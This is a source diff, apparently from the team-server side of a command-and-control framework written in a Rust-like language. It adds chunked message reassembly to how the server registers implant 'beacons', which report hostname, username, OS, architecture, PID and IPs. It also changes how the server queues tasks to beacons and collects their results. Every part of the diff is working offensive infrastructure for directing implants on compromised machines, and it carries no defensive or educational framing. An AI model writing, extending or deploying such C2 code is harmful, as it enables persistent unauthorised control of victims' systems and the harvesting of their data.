@@ -44,6 +44,7 @@ struct BeaconRec {
     jitter: u8,
     online: bool,
     pending: Vec<u64>,
+    reasm: c2.chunk.Reassembler,
 }
 
 struct TaskRec {
@@ -293,7 +294,7 @@ fn flush_tasks(mut beacons: Vec<BeaconRec>, mut tasks: Vec<TaskRec>, idx: u64) {
                     arg1: tasks[ti].arg1.clone(),
                     arg2: tasks[ti].arg2.clone(),
                 }
-                if c2.kcp.send(mut beacons[idx].kcp, c2.msg.encode_task(tmsg)) {
+                if c2.chunk.send(mut beacons[idx].kcp, tid, c2.msg.encode_task(tmsg)) {
                     tasks[ti].state = 1
                 } else {
                     beacons[idx].pending.push(tid)
@@ -332,6 +333,7 @@ fn handle_packet(mut beacons: Vec<BeaconRec>, mut tasks: Vec<TaskRec>, mut clien
                         jitter: 20,
                         online: true,
                         pending: Vec.new<u64>(),
+                        reasm: c2.chunk.Reassembler.new(),
                     }
                     beacons.push(rec)
                     beacons.len() - 1
@@ -342,66 +344,81 @@ fn handle_packet(mut beacons: Vec<BeaconRec>, mut tasks: Vec<TaskRec>, mut clien
             c2.kcp.input(mut beacons[idx].kcp, plain.view_of(), now)
             loop {
                 let mb_opt = c2.kcp.recv(mut beacons[idx].kcp)
+                let ready = Vec.new<c2.msg.Message>()
                 match mb_opt {
                     .Some(mb) => {
                         let msg_opt = c2.msg.decode(move mb)
                         match msg_opt {
                             .Some(m) => match m {
-                                c2.msg.Message.Hello(h) => {
-                                    let old_opt: Option<u64> = .None
-                                    for i in 0..beacons.len() {
-                                        if i != idx && beacons[i].registered && beacons[i].id == h.beacon_id {
-                                            old_opt = .Some(i)
-                                        }
-                                    }
-                                    if old_opt is .Some(oi) {
-                                        let old_pend = beacons[oi].pending.clone()
-                                        for tid in old_pend { beacons[idx].pending.push(tid) }
-                                        let _removed: Option<BeaconRec> = try { .Some(beacons.remove(oi)?) } catch { _ => .None }
-                                        if oi < idx { idx -= 1 }
-                                    }
-                                    beacons[idx].id = h.beacon_id
-                                    beacons[idx].registered = true
-                                    beacons[idx].hostname = h.hostname.clone()
-                                    beacons[idx].username = h.username.clone()
-                                    beacons[idx].os = h.os.clone()
-                                    beacons[idx].arch = h.arch.clone()
-                                    beacons[idx].pid = h.pid
-                                    beacons[idx].ips = h.ips.clone()
-                                    beacons[idx].info = h.info.clone()
-                                    beacons[idx].sleep_ms = h.sleep_ms
-                                    beacons[idx].jitter = h.jitter
-                                    beacons[idx].online = true
-                                    beacons[idx].last_seen = now
-                                    let ack = c2.msg.HelloAck { beacon_id: h.beacon_id, sleep_ms: h.sleep_ms, jitter: h.jitter }
-                                    let _ = c2.kcp.send(mut beacons[idx].kcp, c2.msg.encode_hello_ack(ack))
-                                    let ev = "checkin ${h.beacon_id} ${h.hostname} ${h.username} ${h.os} ${h.arch} ${beacons[idx].addr}"
-                                    emit_event(mut events, mut clients, ev)
-                                },
-                                c2.msg.Message.Poll(bid) => {
-                                    let _ = c2.kcp.send(mut beacons[idx].kcp, c2.msg.encode_pong(bid))
-                                },
-                                c2.msg.Message.Result(r) => {
-                                    for i in 0..tasks.len() {
-                                        if tasks[i].id == r.task_id {
-                                            tasks[i].state = 2
-                                            tasks[i].status = r.status
-                                            tasks[i].output = r.output.clone()
-                                            tasks[i].done_ms = now
-                                            let ev = "result ${r.task_id} ${tasks[i].beacon_id} ${c2.msg.op_name(tasks[i].op)} ${r.status} ${r.output.len()}"
-                                            emit_event(mut events, mut clients, ev)
-                                        }
+                                c2.msg.Message.Chunk(c) => {
+                                    match c2.chunk.push(mut beacons[idx].reasm, c) {
+                                        .Some(full) => match c2.msg.decode(move full) {
+                                            .Some(dm) => ready.push(dm),
+                                            .None => { },
+                                        },
+                                        .None => { },
                                     }
                                 },
-                                c2.msg.Message.Ping(bid) => {
-                                    let _ = c2.kcp.send(mut beacons[idx].kcp, c2.msg.encode_pong(bid))
-                                },
-                                _ => { },
+                                other => ready.push(other),
                             },
                             .None => { },
                         }
                     },
                     .None => break,
+                }
+                for m in ready {
+                    match m {
+                        c2.msg.Message.Hello(h) => {
+                            let old_opt: Option<u64> = .None
+                            for i in 0..beacons.len() {
+                                if i != idx && beacons[i].registered && beacons[i].id == h.beacon_id {
+                                    old_opt = .Some(i)
+                                }
+                            }
+                            if old_opt is .Some(oi) {
+                                let old_pend = beacons[oi].pending.clone()
+                                for tid in old_pend { beacons[idx].pending.push(tid) }
+                                let _removed: Option<BeaconRec> = try { .Some(beacons.remove(oi)?) } catch { _ => .None }
+                                if oi < idx { idx -= 1 }
+                            }
+                            beacons[idx].id = h.beacon_id
+                            beacons[idx].registered = true
+                            beacons[idx].hostname = h.hostname.clone()
+                            beacons[idx].username = h.username.clone()
+                            beacons[idx].os = h.os.clone()
+                            beacons[idx].arch = h.arch.clone()
+                            beacons[idx].pid = h.pid
+                            beacons[idx].ips = h.ips.clone()
+                            beacons[idx].info = h.info.clone()
+                            beacons[idx].sleep_ms = h.sleep_ms
+                            beacons[idx].jitter = h.jitter
+                            beacons[idx].online = true
+                            beacons[idx].last_seen = now
+                            let ack = c2.msg.HelloAck { beacon_id: h.beacon_id, sleep_ms: h.sleep_ms, jitter: h.jitter }
+                            let _ = c2.kcp.send(mut beacons[idx].kcp, c2.msg.encode_hello_ack(ack))
+                            let ev = "checkin ${h.beacon_id} ${h.hostname} ${h.username} ${h.os} ${h.arch} ${beacons[idx].addr}"
+                            emit_event(mut events, mut clients, ev)
+                        },
+                        c2.msg.Message.Poll(bid) => {
+                            let _ = c2.kcp.send(mut beacons[idx].kcp, c2.msg.encode_pong(bid))
+                        },
+                        c2.msg.Message.Result(r) => {
+                            for i in 0..tasks.len() {
+                                if tasks[i].id == r.task_id {
+                                    tasks[i].state = 2
+                                    tasks[i].status = r.status
+                                    tasks[i].output = r.output.clone()
+                                    tasks[i].done_ms = now
+                                    let ev = "result ${r.task_id} ${tasks[i].beacon_id} ${c2.msg.op_name(tasks[i].op)} ${r.status} ${r.output.len()}"
+                                    emit_event(mut events, mut clients, ev)
+                                }
+                            }
+                        },
+                        c2.msg.Message.Ping(bid) => {
+                            let _ = c2.kcp.send(mut beacons[idx].kcp, c2.msg.encode_pong(bid))
+                        },
+                        _ => { },
+                    }
                 }
             }
             flush_tasks(mut beacons, mut tasks, idx)
